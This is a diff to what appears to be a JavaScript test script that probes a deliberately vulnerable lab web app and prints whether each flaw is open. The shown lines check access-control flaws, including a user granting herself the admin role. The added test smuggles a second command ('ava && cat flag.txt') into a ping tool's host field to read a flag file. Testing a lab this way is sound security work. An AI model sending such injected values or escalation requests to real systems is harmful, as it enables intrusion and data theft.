@@ -54,6 +54,10 @@ check("IDOR-3", r3.status === 204, `DELETE /posts/${victim.id} → ${r3.status}`
 const r6 = await call("PATCH", `/admin/users/${eveId}`, { role: "admin" });
 check("IDOR-6", r6.status === 200 && r6.json.role === "admin", `PATCH /admin/users/${eveId} {role: admin} → ${r6.status}`);
 
+// CMDI-1: inject a second command into the ping tool and read the flag.
+const rc = await call("POST", "/tools/ping", { host: "ava && cat flag.txt" });
+check("CMDI-1", rc.status === 200 && String(rc.json?.output).includes("project red team kit works"), `POST /tools/ping "ava && cat flag.txt" → ${rc.status}`);
+
 results.sort((a, b) => a[0].localeCompare(b[0]));
 for (const [id, open, detail] of results) console.log(`${open ? "OPEN  " : "CLOSED"}  ${id}  ${detail}`);
 console.log("\nData was changed. Run `npm run db:seed` to reset.");
